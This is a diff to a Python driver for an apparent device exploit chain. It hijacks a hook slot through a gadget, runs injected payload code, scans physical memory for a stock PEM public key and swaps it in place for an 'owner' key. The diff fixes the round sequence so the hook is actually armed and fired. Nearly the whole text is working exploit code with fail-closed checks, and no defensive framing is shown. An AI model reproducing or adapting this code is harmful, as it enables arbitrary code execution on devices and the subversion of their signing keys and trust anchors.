@@ -345,24 +345,25 @@ def guard(mod, io, print_fn=print):
 STATUS_OFF = 0x24  # payload verdict word: OUT+0x24 in both phases
 
 
-def run_round(link, io, mod, guarded_at, code_image, pa, pem, print_fn=print):
-    """One composed round (the proven T-422 shape):
-    guard -> arm -> write (code exact + REQ 32B only + split PEM) with
-    readback -> counter seed -> trigger -> capture (payload verdict
-    from OUT+0x24) -> restore-and-verify (try/finally: EVERY path,
-    including exceptions, restores the hook; the record carries the
-    REAL restore result). Returns (record, capture); the record's
-    status is "PAYLOAD_REFUSED" on any non-1 payload verdict (the
-    caller must abort the copy — never report it OK)."""
+def run_round(link, io, mod, guarded_at, chosen, code_image, pa, pem, print_fn=print):
+    """One composed round (the T-422 shape):
+    guard -> write (code exact + REQ 32B only + split PEM) with
+    readback -> warm-up pop -> arm(MERGED_GADGET) -> pop ->
+    restore+verify -> REWRITE the OUT-window material (REQ + split
+    PEM + re-read; T-424 discipline) -> counter seed (post-gadget,
+    immediately before the payload arm — never before the gadget
+    phase, which the gadget phase rewrites the scratch window)
+    -> arm(CODE_VA) -> pop -> capture (payload verdict from OUT+0x24)
+    -> restore-and-verify (try/finally: EVERY path, including
+    exceptions, restores the hook; the record carries the REAL
+    restore result). Returns (record, capture); the record's status
+    is "PAYLOAD_REFUSED" on any non-1 payload verdict (the caller
+    must abort the copy — never report it OK)."""
     t0 = time.time()
     rec = None
     try:
         if not guard(mod, io, print_fn):
             return {"status": "GUARD_FAIL"}, None
-        try:
-            link.arm() if hasattr(link, "arm") else None
-        except Exception:
-            pass
         req, pem1, pem2 = make_req_pem(pa, pem)
         if not wr_data_exact(link, INST_OFF, code_image):
             return {"status": "WRITE_FAIL"}, None
@@ -375,21 +376,40 @@ def run_round(link, io, mod, guarded_at, code_image, pa, pem, print_fn=print):
             return {"status": "REQ_FAIL"}, None
         if not wr_data_exact(link, OUT_OFF + 0x40, pem2 + b"\0" * (116 - len(pem2))):
             return {"status": "REQ_FAIL"}, None
-        # Per-round counter seed (the proven discipline): the OUT+0x20 word
-        # block only (counter +0x20, the +0x24 NOTHING-COPIED sentinel the
-        # payload must overwrite, both re-seeded here and never touched
-        # again by the driver). The payload-recorded original (+0x34),
-        # slot/MVA (+0x30/+0x38) and verdict (+0x3C) are outside this
-        # block and survive across the phase-1 -> phase-2 gap.
+        if not warm_pop(io, chosen):
+            return {"status": "WARM_FAIL"}, None
+        if not arm(mod, link, io, guarded_at, MERGED_GADGET, ZP_WORKER):
+            restore_and_verify(mod, io, print_fn); return {"status": "GADGET_FAIL"}, None
+        if not warm_pop(io, chosen):
+            restore_and_verify(mod, io, print_fn); return {"status": "GADGET_FAIL"}, None
+        if not restore_and_verify(mod, io, print_fn):
+            return {"status": "GADGET_FAIL"}, None
+        # Post-gadget REWRITE + re-read of the REQ/PEM window material
+        # (T-424 discipline: the warm-up/gadget phase rewrites the
+        # scratch window; the code image survives — T-422's shape).
+        if not wr_data_exact(link, HDR_OFF, req):
+            return {"status": "REQ_FAIL"}, None
+        if not wr_data_exact(link, PLACE_OFF, pem1):
+            return {"status": "REQ_FAIL"}, None
+        if not wr_data_exact(link, OUT_OFF + 0x40, pem2 + b"\0" * (116 - len(pem2))):
+            return {"status": "REQ_FAIL"}, None
+        first = rd(link, HDR_OFF)
+        if first is None or struct.unpack("<4I", req[:16])[0] != first[0]:
+            return {"status": "REQ_FAIL"}, None
+        # Per-round counter seed (the proven discipline): the OUT+0x20
+        # word block only, immediately before the payload arm (the
+        # seed belongs to the payload phase — T-422/T-424 both seed
+        # there; seeding before the gadget phase would be destroyed
+        # by it).
         seed_block = struct.pack("<4I", COUNTER_SEED, SENTINEL, 0, 0)
         if not wr_blocks(link, OUT_OFF + 0x20, seed_block):
             return {"status": "REQ_FAIL"}, None
         cap = None
         t1 = time.time()
-        try:
-            link.trigger() if hasattr(link, "trigger") else None
-        except Exception:
-            pass
+        if not arm(mod, link, io, guarded_at, CODE_VA, ZP_WORKER):
+            restore_and_verify(mod, io, print_fn); return {"status": "ARM_FAIL"}, None
+        if not warm_pop(io, chosen):
+            restore_and_verify(mod, io, print_fn); return {"status": "POP_FAIL"}, None
         # Payload verdict: OUT+0x24 == word[1] of the block at +0x20
         # (OUT_OFF+0x24; the +0x20 block carries counter at word[0]).
         status_words = rd(link, OUT_OFF + 0x20)
@@ -410,7 +430,7 @@ def run_round(link, io, mod, guarded_at, code_image, pa, pem, print_fn=print):
         # failure, but the hook never stays armed). The REAL result is
         # recorded into the record (the hardcode was the T-433c V6-b bug:
         # a failed restore still printed in the record as PASS).
-        ok = restore_and_verify(mod, io)
+        ok = restore_and_verify(mod, io, print_fn)
         if rec is not None:
             rec["hook_restore"] = "PASS" if ok else "FAIL"
             rec["restore_ok"] = ok
@@ -441,24 +461,26 @@ def load_read_code():
     return code if _sha(code) == READ_CODE_SHA_FULL else None
 
 
-def _read_round(mod, io, link, entries, print_fn=print):
-    """One read-vehicle round (the T-422 shape every read-only leg uses).
+def _read_round(mod, io, link, guarded_at, chosen, entries, print_fn=print):
+    """One read-vehicle round (the T-422 shape every read-only leg uses):
+    guard -> write -> warm-up pop -> arm(MERGED_GADGET) -> pop ->
+    restore -> seed -> arm(CODE_VA) -> pop -> status/counter/count ->
+    capture -> restore-and-verify on EVERY path (try/finally).
     Returns (status, data, restore_ok) with the REAL restore result:
     the body runs into a holder, the try/finally computes and records
     `restore_and_verify` into the holder on EVERY path, and the
     returned tuple reads the holder — so a failed restore is visible
-    to callers and can never read as a pass (the E1 dead-assignment
-    class: writing the local after the return tuple was built loses
-    the value; here the return is built AFTER the finally). Returns
-    data=None on any failure. Statuses: READ_SHA / READ_GUARD /
-    READ_WRITE / READ_REFUSE / READ_SEED / READ_STATUS / READ_READFAIL
-    / READ_CEILING / READ_OK."""
+    to callers and can never read as a pass. Returns data=None on any
+    failure. Statuses: READ_SHA / READ_GUARD / READ_WRITE / READ_REFUSE
+    / READ_WARM / READ_GADGET / READ_SEED / READ_ARM / READ_POP /
+    READ_STATUS / READ_READFAIL / READ_CEILING / READ_OK."""
     t0 = time.time()
     box = {}
     try:
-        box["res"] = _read_round_body(mod, io, link, entries, t0, print_fn)
+        box["res"] = _read_round_body(mod, io, link, guarded_at, chosen,
+                                      entries, t0, print_fn)
     finally:
-        ok = restore_and_verify(mod, io)
+        ok = restore_and_verify(mod, io, print_fn)
         box["restore_ok"] = ok
         if not ok:
             print_fn("HOOK RESTORE FAILED on read-round exit (fail-closed)")
@@ -466,18 +488,17 @@ def _read_round(mod, io, link, entries, print_fn=print):
     return st, data, box.get("restore_ok", False)
 
 
-def _read_round_body(mod, io, link, entries, t0, print_fn=print):
-    """guard -> arm -> write (table image exact) with readback ->
-    per-round counter seed -> trigger -> 30 s ceiling -> status /
-    counter / count acceptance -> capture (entries copied
-    consecutively to OUT+0x40). Table construction happens before
-    the guard call and a TableConstructionRefused maps to READ_REFUSE
-    (never a traceback). The seed + acceptance mirror T-422's
-    run_one_round and the swap run_round: the shipped vehicle no-ops
-    unless its counter is exactly COUNTER_SEED (leaving SENTINEL in
-    pos, counter unadvanced) — so without the acceptance, a dead read
-    round presents stale bytes as fresh (T-434). Returns (status,
-    data); data is None on failure."""
+def _read_round_body(mod, io, link, guarded_at, chosen, entries, t0, print_fn=print):
+    """The T-422 round shape, mirrored exactly (the live smoke-test
+    divergence: this body previously "triggered" via link.trigger(),
+    an attribute the live Link does not have, so no round ever popped
+    the hook and the payload's counter was never consumed):
+    guard -> write table+image (exact, read back) -> warm-up pop
+    -> arm(MERGED_GADGET) -> pop -> restore+verify ->
+    counter seed (post-gadget, right before the payload arm — the
+    proven position: the gadget phase rewrites the scratch window)
+    -> arm(CODE_VA) -> pop -> status/counter/count acceptance ->
+    capture (OUT+0x40). Returns (status, data); data is None on failure."""
     code = load_read_code()
     if code is None:
         print_fn("T433 READ REFUSED: read payload sha drift (fail-closed)")
@@ -490,16 +511,24 @@ def _read_round_body(mod, io, link, entries, t0, print_fn=print):
         return "READ_REFUSE", None
     if not guard(mod, io, print_fn):
         return "READ_GUARD", None
-    link.arm() if hasattr(link, "arm") else None
     if not wr_data_exact(link, INST_OFF, img):
         return "READ_WRITE", None
-    # Per-round counter seed (the proven discipline, mirroring
-    # run_round): the OUT+0x20 block only, read back; never any
-    # slot/record block.
+    if not warm_pop(io, chosen):
+        print_fn("T433 READ REFUSED: warm-up pop failed"); return "READ_WARM", None
+    if not arm(mod, link, io, guarded_at, MERGED_GADGET, ZP_WORKER):
+        restore_and_verify(mod, io, print_fn); return "READ_GADGET", None
+    if not warm_pop(io, chosen):
+        restore_and_verify(mod, io, print_fn); return "READ_GADGET", None
+    if not restore_and_verify(mod, io, print_fn):
+        print_fn("T433 READ REFUSED: gadget restore failed");
+        return "READ_RESTORE", None
     if not wr_blocks(link, OUT_OFF + 0x20,
                      struct.pack("<4I", COUNTER_SEED, SENTINEL, 0, 0)):
         return "READ_SEED", None
-    link.trigger() if hasattr(link, "trigger") else None
+    if not arm(mod, link, io, guarded_at, CODE_VA, ZP_WORKER):
+        restore_and_verify(mod, io, print_fn); return "READ_ARM", None
+    if not warm_pop(io, chosen):
+        restore_and_verify(mod, io, print_fn); return "READ_POP", None
     if breach(time.time() - t0):
         print_fn(f"T433 READ REFUSED: round exceeded {CEILING_S}s "
                  f"(fail-closed, hook restored+verified)")
@@ -529,7 +558,7 @@ def _read_round_body(mod, io, link, entries, t0, print_fn=print):
     return "READ_OK", bytes(buf[:need])
 
 
-def pre_arm(mod, io, link, guarded_at, pa, pem_stock, print_fn=print):
+def pre_arm(mod, io, link, guarded_at, chosen, pa, pem_stock, print_fn=print):
     """The driver-side pre-arm (design §4.4 item 2, implemented for real):
     read the L1 slot word + the 451B span via the proven read vehicle
     (the T-422 read payload; what the read vehicle can actually read —
@@ -554,7 +583,7 @@ def pre_arm(mod, io, link, guarded_at, pa, pem_stock, print_fn=print):
     # Round 1: slot word + span[0:348]; round 2: span[348:451].
     captured = []
     for entries in rounds:
-        st, data, ok = _read_round(mod, io, link, entries, print_fn)
+        st, data, ok = _read_round(mod, io, link, guarded_at, chosen, entries, print_fn)
         if st != "READ_OK" or not ok:
             return {"status": "PREARM_REFUSE",
                     "checks": {"slot_vs_held": False, "span_vs_stock": False,
@@ -600,11 +629,57 @@ def t422_make_image(code, table, table_va):
     return img
 
 
-def restore_and_verify(mod, io):
+def restore_and_verify(mod, io, print_fn=print):
+    """Hook-restore CHECKED (T-423, mirror of the T-422 driver):
+    _zp_restore returns (ok, back) — unpack it. (Reading the tuple as
+    `== 1` mis-certified every restore at the live smoke test.)"""
     try:
-        return mod._zp_restore(io) == 1
+        ok, back = mod._zp_restore(io, print_fn)
     except Exception:
         return False
+    print_fn("RESTORE+VERIFY: " + ("PASS" if ok else "FAIL"))
+    return ok
+
+
+def arm(mod, link, io, guarded_at, target, expect0):
+    """The proven T-422/T-424 RMW slot arm (verbatim block checks):
+    baseline [expect0, 0, 0] + generation tracking, then the
+    [target, blk[1], blk[2], blk[3]] write with readback."""
+    if guarded_at[0] is not None and io.generation() != guarded_at[0]:
+        if expect0 != ZP_WORKER:
+            print("BRN GUARD: reconnect with slot armed -> restoring"); mod._zp_restore(io, print); return False
+        if not guard(mod, io): print("BRN GUARD: refused after reconnect"); return False
+        guarded_at[0] = io.generation()
+    blk = rd(link, ZP_HOOK_OFF)
+    if blk is None: return False
+    if io.generation() != guarded_at[0]: print("BRN GUARD: reconnect during arm read"); return False
+    if blk[0] != expect0 or blk[1] != 0 or blk[2] != 0: print(f"slot baseline unexpected {[hex(w) for w in blk]}"); return False
+    words = [target, blk[1], blk[2], blk[3]]
+    if not wr(link, ZP_HOOK_OFF, words) or rd(link, ZP_HOOK_OFF) != words: print(f"ARM {target:#x} FAIL"); return False
+    if io.generation() != guarded_at[0]:
+        print("BRN GUARD: reconnect during arm write -> restore + stop"); mod._zp_restore(io, print); return False
+    return True
+
+
+def jpg_handle(mod, io):
+    """Find a JPG object handle (fileType 0x3801), exactly as the
+    T-422/T-424 drivers do (0x1007 handles + 0x1008 per handle)."""
+    code_, _p, data = io.cmd_data(0x1007, [0x00010001, 0x3800, 0])
+    handles = []
+    if code_ == OK: handles, _how = mod._go_parse_handles(data)
+    if not handles:
+        code_, _p, data = io.cmd_data(0x1007, [0x00010001, 0, 0])
+        if code_ != OK: return None
+        handles, _how = mod._go_parse_handles(data)
+    for cand in sorted(handles):
+        code_, _p, odata = io.cmd_data(0x1008, [cand])
+        if code_ == OK and len(odata) >= 6 and struct.unpack("<H", odata[4:6])[0] == ZP_JPG: return cand
+    return None
+
+
+def warm_pop(io, chosen):
+    code_, _, _ = io.cmd_data(0x1008, [chosen])
+    return code_ == OK
 
 
 SWEEP_MAGIC = 0x31505753
@@ -630,22 +705,21 @@ def load_sweep_inputs():
     return code, der, b64
 
 
-def _sweep_round(mod, io, link, base, code, der, b64, print_fn=print):
-    """One SCAN round at chunk [base, base+CHUNK): write code +
-    header + patterns (never the driver PEM — the patterns are the
-    pinned DER/B64 prefixes) with readback, seed, trigger, harvest
-    PA words. Returns (status, hits, restore_ok) with the REAL restore
-    result (stale-data rule: the restore is computed before the
-    tuple is built, never discarded); a count above the layout-B
-    72-word cap is a fail-closed SCAN_CAP (never truncate silently);
-    a breach of the per-round 30 s ceiling is SCAN_CEILING."""
+def _sweep_round(mod, io, link, guarded_at, chosen, base, code, der, b64, print_fn=print):
+    """One SCAN round at chunk [base, base+CHUNK) — the T-424 shape,
+    mirrored exactly (warm-up pop, arm(MERGED_GADGET), pop, restore,
+    REQ + pattern REWRITE post-gadget with re-read, seed, arm(CODE_VA),
+    pop, status-gated capture). Returns (status, hits, restore_ok)
+    with the REAL restore result (computed before the tuple is built,
+    never discarded). A count above the layout-B 72-word cap is a
+    fail-closed SCAN_CAP; a 30 s ceiling breach is SCAN_CEILING."""
     t0 = time.time()
     box = {}
     try:
-        box["res"] = _sweep_round_body(mod, io, link, base, code, der, b64,
-                                       t0, print_fn)
+        box["res"] = _sweep_round_body(mod, io, link, guarded_at, chosen,
+                                       base, code, der, b64, t0, print_fn)
     finally:
-        ok = restore_and_verify(mod, io)
+        ok = restore_and_verify(mod, io, print_fn)
         box["restore_ok"] = ok
         if not ok:
             print_fn("HOOK RESTORE FAILED on sweep-round exit (fail-closed)")
@@ -653,10 +727,13 @@ def _sweep_round(mod, io, link, base, code, der, b64, print_fn=print):
     return st, hits, box.get("restore_ok", False)
 
 
-def _sweep_round_body(mod, io, link, base, code, der, b64, t0, print_fn=print):
+def _sweep_round_body(mod, io, link, guarded_at, chosen, base, code, der, b64, t0, print_fn=print):
     if not guard(mod, io, print_fn):
         return "SCAN_GUARD", []
-    link.arm() if hasattr(link, "arm") else None
+    # Pre-gadget write of the code image + the sweep REQ material;
+    # the WRITER-class phase (warm-up + gadget pops) can clobber the
+    # OUT-window material — exactly as T-424 does, everything in the
+    # scratch/rewrite window is written again post-gadget, below.
     if not wr_data_exact(link, INST_OFF, code):
         return "SCAN_WRITE", []
     hdr = struct.pack("<III", SWEEP_MAGIC, base, CHUNK) + b"\0" * 28
@@ -666,10 +743,34 @@ def _sweep_round_body(mod, io, link, base, code, der, b64, t0, print_fn=print):
         return "SCAN_WRITE", []
     if not wr_data_exact(link, OUT_OFF + DER_OFF, der):
         return "SCAN_WRITE", []
+    if not warm_pop(io, chosen):
+        return "SCAN_WARM", []
+    if not arm(mod, link, io, guarded_at, MERGED_GADGET, ZP_WORKER):
+        restore_and_verify(mod, io, print_fn); return "SCAN_GADGET", []
+    if not warm_pop(io, chosen):
+        restore_and_verify(mod, io, print_fn); return "SCAN_GADGET", []
+    if not restore_and_verify(mod, io, print_fn):
+        return "SCAN_RESTORE_FAIL", []
+    # Post-gadget rewrite + re-read of the OUT-window REQ material
+    # (T-424 rewrite discipline).
+    if not wr_data_exact(link, HDR_OFF, hdr):
+        return "SCAN_WRITE", []
+    if not wr_data_exact(link, OUT_OFF + B64_OFF, b64):
+        return "SCAN_WRITE", []
+    if not wr_data_exact(link, OUT_OFF + DER_OFF, der):
+        return "SCAN_WRITE", []
+    if wr_data_exact(link, HDR_OFF, hdr) is None:
+        return "SCAN_WRITE", []
+    first = rd(link, HDR_OFF)
+    if first is None or struct.unpack("<4I", hdr[:16])[0] != first[0]:
+        return "SCAN_WRITE", []
     if not wr_blocks(link, OUT_OFF + 0x20,
                      struct.pack("<4I", COUNTER_SEED, SENTINEL, 0, 0)):
         return "SCAN_WRITE", []
-    link.trigger() if hasattr(link, "trigger") else None
+    if not arm(mod, link, io, guarded_at, CODE_VA, ZP_WORKER):
+        restore_and_verify(mod, io, print_fn); return "SCAN_ARM", []
+    if not warm_pop(io, chosen):
+        restore_and_verify(mod, io, print_fn); return "SCAN_POP", []
     if breach(time.time() - t0):
         print_fn(f"T433 SWEEP REFUSED: round exceeded {CEILING_S}s "
                  f"(fail-closed, hook restored+verified)")
@@ -694,19 +795,19 @@ def _sweep_round_body(mod, io, link, base, code, der, b64, t0, print_fn=print):
     return "SCAN_OK", hits[:count]
 
 
-def _harvest_context(mod, io, link, pa, print_fn=print):
+def _harvest_context(mod, io, link, guarded_at, chosen, pa, print_fn=print):
     """R-final context for one hit (before 64 B, after 256 B, the
     page-base read), or None on any failure (fail-closed: the hit is
     never classified without its context). Never authorizes."""
     try:
-        st, data, ok = _read_round(mod, io, link,
+        st, data, ok = _read_round(mod, io, link, guarded_at, chosen,
             [(pa - 64, 64, desc_for(pa - 64)),
              (pa + 451, 256, desc_for(pa + 451))], print_fn)
         if st != "READ_OK" or not ok:
             return None
         before, after = data[:64], data[64:]
         page = pa & ~0xFFF
-        st2, data2, ok2 = _read_round(mod, io, link,
+        st2, data2, ok2 = _read_round(mod, io, link, guarded_at, chosen,
             [(page, 64, desc_for(page)), (pa, 64, desc_for(pa))], print_fn)
         if st2 != "READ_OK" or not ok2:
             return None
@@ -717,7 +818,7 @@ def _harvest_context(mod, io, link, pa, print_fn=print):
         return None
 
 
-def leg_scan(mod, io, link, print_fn=print):
+def leg_scan(mod, io, link, guarded_at, chosen, print_fn=print):
     """SCAN (design §4.2): the T-424 sweep over [LINUX_LO, LINUX_HI)
     in 62 two-MiB chunks, R-final context harvest per hit, then
     classify_hits on the harvested bytes (the design's operational
@@ -732,7 +833,7 @@ def leg_scan(mod, io, link, print_fn=print):
     hits = []
     for k in range(NCHUNKS):
         base = LINUX_LO + k * CHUNK
-        st, chunk_hits, ok = _sweep_round(mod, io, link, base, code, der, b64, print_fn)
+        st, chunk_hits, ok = _sweep_round(mod, io, link, guarded_at, chosen, base, code, der, b64, print_fn)
         if st != "SCAN_OK":
             print_fn(f"SCAN FAILED at chunk {k} ({base:#x}): {st}")
             return {"status": st}
@@ -742,7 +843,7 @@ def leg_scan(mod, io, link, print_fn=print):
         hits.extend(chunk_hits)
     context = {}
     for pa in hits:
-        ctx = _harvest_context(mod, io, link, pa, print_fn)
+        ctx = _harvest_context(mod, io, link, guarded_at, chosen, pa, print_fn)
         if ctx is None:
             print_fn(f"SCAN FAILED: R-final context unreadable at {pa:#x}")
             return {"status": "SCAN_FAULT"}
@@ -760,7 +861,7 @@ def leg_scan(mod, io, link, print_fn=print):
             "hits": hits, "other": other, "labels": labels}
 
 
-def leg_r0(mod, io, link, print_fn=print):
+def leg_r0(mod, io, link, guarded_at, chosen, print_fn=print):
     """R0 (design §4.2 tooling subset, honestly re-scoped): the
     host-side full-window L1 descriptor dump — every 1 MiB-section
     word in [0x780, 0x7FB] via the read vehicle, compared word-for-
@@ -771,8 +872,8 @@ def leg_r0(mod, io, link, print_fn=print):
     lo, hi = 0x3F005E00, 0x3F006000  # L1 slots idx 0x780..0x7FB
     try:
         # The read vehicle caps a round at 352 B: two rounds.
-        st1, d1, ok1 = _read_round(mod, io, link, [(lo, 352, desc_for(lo))], print_fn)
-        st2, d2, ok2 = _read_round(mod, io, link,
+        st1, d1, ok1 = _read_round(mod, io, link, guarded_at, chosen, [(lo, 352, desc_for(lo))], print_fn)
+        st2, d2, ok2 = _read_round(mod, io, link, guarded_at, chosen,
                                    [(lo + 352, 160, desc_for(lo + 352))], print_fn)
         st, data = ("READ_OK" if st1 == "READ_OK" and st2 == "READ_OK" else f"{st1}/{st2}"), \
             (d1 + d2) if st1 == "READ_OK" and st2 == "READ_OK" else None
@@ -795,18 +896,18 @@ def leg_r0(mod, io, link, print_fn=print):
     return {"status": "R0_PASS" if ok else "R0_FAIL", "checks": checks}
 
 
-def _read_span(mod, io, link, pa, print_fn=print):
+def _read_span(mod, io, link, guarded_at, chosen, pa, print_fn=print):
     """Read the 451 B span at PA in two vehicle rounds (each ≤ 352 B).
     Returns (status, data); READ_RESTORE means a round read fine but
     its hook restore failed (data is None — never data from a failed
     restore); other statuses are the _read_round vocabulary."""
     try:
-        st1, d1, ok1 = _read_round(mod, io, link, [(pa, 348, desc_for(pa))], print_fn)
+        st1, d1, ok1 = _read_round(mod, io, link, guarded_at, chosen, [(pa, 348, desc_for(pa))], print_fn)
         if st1 != "READ_OK":
             return st1, None
         if not ok1:
             return "READ_RESTORE", None
-        st2, d2, ok2 = _read_round(mod, io, link,
+        st2, d2, ok2 = _read_round(mod, io, link, guarded_at, chosen,
                                    [(pa + 348, 103, desc_for(pa + 348))], print_fn)
         if st2 != "READ_OK":
             return st2, None
@@ -817,7 +918,7 @@ def _read_span(mod, io, link, pa, print_fn=print):
         return "READ_REFUSE", None
 
 
-def leg_reverify(mod, io, link, pas, stock_pem, print_fn=print):
+def leg_reverify(mod, io, link, guarded_at, chosen, pas, stock_pem, print_fn=print):
     """REVERIFY (design §4.4 advisory): re-read both spans before
     the GO leg. The byte comparison is advisory (warns early, never
     authorizes the remap — the authoritative in-payload check
@@ -826,7 +927,7 @@ def leg_reverify(mod, io, link, pas, stock_pem, print_fn=print):
     detail = {}
     restore_fail = False
     for pa in pas:
-        st, data = _read_span(mod, io, link, pa, print_fn)
+        st, data = _read_span(mod, io, link, guarded_at, chosen, pa, print_fn)
         detail[hex(pa)] = (st == "READ_OK" and data == stock_pem)
         restore_fail = restore_fail or (st == "READ_RESTORE")
     if restore_fail:
@@ -867,12 +968,12 @@ def gonogo_go(cpu1_word, target_word):
     return (low & 0x3) == 0x2 and ((low >> 16) & 1) == 1 and ((low >> 12) & 0x7) == 0b101
 
 
-def leg_gonogo(mod, io, link, pas, print_fn=print):
+def leg_gonogo(mod, io, link, guarded_at, chosen, pas, print_fn=print):
     """GONOGO (design §4.3 / T-420 §2.1-§2.4): the six CPU0-only
     reads LAST among new-address reads, interpreted Row-5-first;
     GO iff §2.4 says so. AMBIGUOUS/FAULT -> NO-GO."""
     try:
-        st, data, ok = _read_round(mod, io, link,
+        st, data, ok = _read_round(mod, io, link, guarded_at, chosen,
             [(va, ln, desc_for(va)) for va, ln in GONOGO], print_fn)
         if st != "READ_OK" or not ok:
             return {"status": "GONOGO_FAULT"}
@@ -914,20 +1015,20 @@ def _spki_ok(pem):
     return len(der) == 294 and der[:4] == b"\x30\x82\x01\x22"
 
 
-def leg_reread(mod, io, link, pas, owner_pem, print_fn=print):
+def leg_reread(mod, io, link, guarded_at, chosen, pas, owner_pem, print_fn=print):
     """REREAD (design §4.6): after both restores, read both spans
     again and require byte-exact memcmp vs the owner PEM plus the
     complete-PEM parse check. Either failing aborts the verify step."""
     detail = {}
     for pa in pas:
-        st, data = _read_span(mod, io, link, pa, print_fn)
+        st, data = _read_span(mod, io, link, guarded_at, chosen, pa, print_fn)
         detail[hex(pa)] = (st == "READ_OK" and data == owner_pem and _spki_ok(data))
     ok = all(detail.values())
     print_fn(f"REREAD: {detail} -> {'PASS' if ok else 'FAIL (abort the verify step)'}")
     return {"status": "REREAD_PASS" if ok else "REREAD_FAIL", "detail": detail}
 
 
-def leg_doubleread(mod, io, link, pas, owner_pem, reread, print_fn=print):
+def leg_doubleread(mod, io, link, guarded_at, chosen, pas, owner_pem, reread, print_fn=print):
     """DOUBLEREAD (design §4 tail): the final stability double-read —
     one more read of each span, required to equal the REREAD result
     (byte-exact the owner PEM, parse-valid, and the REREAD leg
@@ -935,7 +1036,7 @@ def leg_doubleread(mod, io, link, pas, owner_pem, reread, print_fn=print):
     instability — is an abort, never a pass."""
     detail = {}
     for pa in pas:
-        st, data = _read_span(mod, io, link, pa, print_fn)
+        st, data = _read_span(mod, io, link, guarded_at, chosen, pa, print_fn)
         detail[hex(pa)] = (st == "READ_OK" and data == owner_pem
                            and _spki_ok(data))
     ok = all(detail.values()) and reread.get("status") == "REREAD_PASS"
@@ -944,7 +1045,7 @@ def leg_doubleread(mod, io, link, pas, owner_pem, reread, print_fn=print):
             "detail": detail}
 
 
-def leg_swap(mod, io, link, pas, owner_pem, stock_pem, print_fn=print):
+def leg_swap(mod, io, link, guarded_at, chosen, pas, owner_pem, stock_pem, print_fn=print):
     """SWAP (design §4.5, two-phase per §3.1): per copy, pre-arm
     (stock + slot, fail-closed) then P1 + P2 rounds, ordered
     R40-P1, R40-P2, R60-P1, R60-P2. ANY non-1 payload verdict
@@ -952,14 +1053,14 @@ def leg_swap(mod, io, link, pas, owner_pem, stock_pem, print_fn=print):
     a payload refusal is never reported OK."""
     recs = []
     for pa, name in ((pas[0], "R40"), (pas[1], "R60")):
-        pre = pre_arm(mod, io, link, time.time(), pa, stock_pem, print_fn)
+        pre = pre_arm(mod, io, link, guarded_at, chosen, pa, stock_pem, print_fn)
         if pre.get("status") != "PREARM_PASS":
             print_fn(f"PRE-ARM {name} FAILED: {pre} (no swap round armed)")
             return {"status": "SWAP_PREARM_FAIL", "recs": recs}
         for phase, code_name in (("P1", "t433_swap_p1.bin"),
                                  ("P2", "t433_swap_p2.bin")):
             code_image = open(os.path.join(PAYLOAD_DIR, code_name), "rb").read()
-            rec, _ = run_round(link, io, mod, time.time(), code_image,
+            rec, _ = run_round(link, io, mod, guarded_at, chosen, code_image,
                                pa, owner_pem, print_fn)
             recs.append((name, phase, rec))
             if rec.get("status") != "OK":
@@ -1090,10 +1191,13 @@ def real_run(mod, io, link, owner_pem, print_fn=print):
     gated) -> REREAD (memcmp + complete-PEM) -> DOUBLEREAD (final
     stability double-read) before any menu step.
     The swap PAs come from the scan's own classification — there is
-    no caller-supplied PA. Never invoked in this build cycle (no
-    hardware). Return codes: 0 OK; 5 swap refused; 6 stock/owner/
-    pre-arm refusal; 7 scan abort; 8 NO-GO; 9 re/double-read fail;
-    10 R0."""
+    no caller-supplied PA. `jpg_handle` and the generation-tracked
+    `arm` calls mirror the pinned T-422/T-424 session bootstrap
+    exactly: one session, one chosen handle, one generation anchor.
+    Never invoked in this build cycle (no hardware). Return codes:
+    0 OK; 1 no JPG handle (fail-closed); 5 swap refused; 6 stock/
+    owner/pre-arm refusal; 7 scan abort; 8 NO-GO; 9 re/double-read
+    fail; 10 R0."""
     stock_pem = load_stock_pem()
     if stock_pem is None:
         print_fn("REFUSED: stock PEM unpinnable (missing/hash-mismatch, fail-closed)")
@@ -1102,47 +1206,52 @@ def real_run(mod, io, link, owner_pem, print_fn=print):
         print_fn("REFUSED: owner PEM is not a complete 451B/294B SPKI PEM "
                  "(host 451+294 gate, fail-closed)")
         return 6
+    guarded_at = [io.generation()]
+    chosen = jpg_handle(mod, io)
+    if chosen is None:
+        print_fn("REFUSED: no JPG handle found (fail-closed)")
+        return 1
 
     print_fn("leg R0")
-    r0 = leg_r0(mod, io, link, print_fn)
+    r0 = leg_r0(mod, io, link, guarded_at, chosen, print_fn)
     if r0["status"] != "R0_PASS":
         print_fn(f"R0 FAILED: {r0['status']}")
         return 10
 
     print_fn("leg SCAN")
-    scan = leg_scan(mod, io, link, print_fn)
+    scan = leg_scan(mod, io, link, guarded_at, chosen, print_fn)
     if scan["status"] != "SCAN_OK":
         print_fn(f"SCAN FAILED: {scan['status']}")
         return 7
     pas = (scan["r40"], scan["r60"])
 
     print_fn("leg REVERIFY (advisory)")
-    rv = leg_reverify(mod, io, link, pas, stock_pem, print_fn)
+    rv = leg_reverify(mod, io, link, guarded_at, chosen, pas, stock_pem, print_fn)
     if rv["status"] == "REVERIFY_FAULT":
         print_fn("REVERIFY FAILED: hook restore failed")
         return 9
 
     print_fn("leg GONOGO")
-    g = leg_gonogo(mod, io, link, pas, print_fn)
+    g = leg_gonogo(mod, io, link, guarded_at, chosen, pas, print_fn)
     if g["status"] != "GONOGO_GO":
         print_fn(f"GONOGO FAILED: {g['status']}")
         return 8
 
     print_fn("leg SWAP")
-    swap = leg_swap(mod, io, link, pas, owner_pem, stock_pem, print_fn)
+    swap = leg_swap(mod, io, link, guarded_at, chosen, pas, owner_pem, stock_pem, print_fn)
     if swap["status"] == "SWAP_PREARM_FAIL":
         return 6
     if swap["status"] != "SWAP_OK":
         return 5
 
     print_fn("leg REREAD")
-    rr = leg_reread(mod, io, link, pas, owner_pem, print_fn)
+    rr = leg_reread(mod, io, link, guarded_at, chosen, pas, owner_pem, print_fn)
     if rr["status"] != "REREAD_PASS":
         print_fn(f"REREAD FAILED: {rr['status']}")
         return 9
 
     print_fn("leg DOUBLEREAD")
-    dr = leg_doubleread(mod, io, link, pas, owner_pem, rr, print_fn)
+    dr = leg_doubleread(mod, io, link, guarded_at, chosen, pas, owner_pem, rr, print_fn)
     if dr["status"] != "DOUBLEREAD_PASS":
         print_fn(f"DOUBLEREAD FAILED: {dr['status']}")
         return 9
